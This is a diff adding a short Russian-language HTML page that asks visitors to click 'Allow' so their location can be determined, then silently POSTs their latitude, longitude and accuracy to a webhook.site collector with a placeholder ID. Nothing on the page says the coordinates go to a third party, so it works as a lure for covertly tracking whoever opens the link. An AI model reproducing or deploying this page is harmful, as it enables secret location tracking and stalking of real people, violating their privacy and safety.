@@ -1,0 +1,30 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<title>Location</title>
+</head>
+<body>
+<h3>Нажмите «Разрешить», чтобы определить местоположение</h3>
+
+<script>
+navigator.geolocation.getCurrentPosition(
+  function(pos) {
+    fetch("https://webhook.site/ВСТАВЬ_ID", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({
+        latitude: pos.coords.latitude,
+        longitude: pos.coords.longitude,
+        accuracy: pos.coords.accuracy
+      })
+    });
+    document.body.innerHTML = "Готово";
+  },
+  function() {
+    document.body.innerHTML = "Доступ к геолокации не разрешён";
+  }
+);
+</script>
+</body>
+</html>
